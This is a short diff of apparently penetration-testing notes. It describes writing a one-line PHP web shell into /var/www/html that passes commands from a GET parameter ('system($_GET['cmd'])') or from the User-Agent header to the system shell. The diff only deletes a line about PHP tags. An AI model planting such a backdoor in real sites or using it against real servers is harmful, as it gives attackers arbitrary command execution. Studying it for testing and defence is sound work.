@@ -21,7 +21,7 @@
 * /var/www/html
 * create php file using 'system' function for commands passed through GET parameters:
 * * 1 line script
-* * <?php and ?> to open and close
+* * 
 * * * system($_GET['cmd']);
 * * * system($_SERVER['HTTP_USER_AGENT'])
 
